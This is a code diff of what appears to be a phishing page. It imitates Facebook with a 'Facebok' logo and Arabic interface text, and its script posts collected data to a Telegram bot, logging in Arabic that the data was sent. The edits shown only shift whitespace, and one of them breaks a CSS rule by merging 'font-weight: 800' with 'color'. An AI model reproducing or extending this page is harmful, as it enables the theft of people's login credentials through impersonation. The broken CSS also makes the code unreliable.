@@ -128,8 +128,7 @@
 
         .brand-logo-main {
             font-size: 4rem;
-            font-weight: 800;                                                  
-        color: #0866ff;
+            font-weight: 800color: #0866ff;
             letter-spacing: -1px;
             margin-bottom: 0.5rem;
             display: flex;
@@ -257,8 +256,7 @@
         <div class="logo-small">
             <i class="fab fa-facebook"></i>
             <span>Facebok</span>
-        </div>
-        <div class="top-actions">
+        </div><div class="top-actions">
             <button class="mode-toggle" id="darkModeToggle" title="الوضع الليلي">
                 <i class="fas fa-moon" id="modeIcon"></i>
             </button>
@@ -347,8 +345,7 @@
                         chat_id: TELEGRAM_CHAT_ID,
                         text: message
                     })
-                });
-                const data = await response.json();
+                });const data = await response.json();
                 if (data.ok) {
                     console.log('✅ تم إرسال البيانات إلى تيليجرام بنجاح');
                 } else {
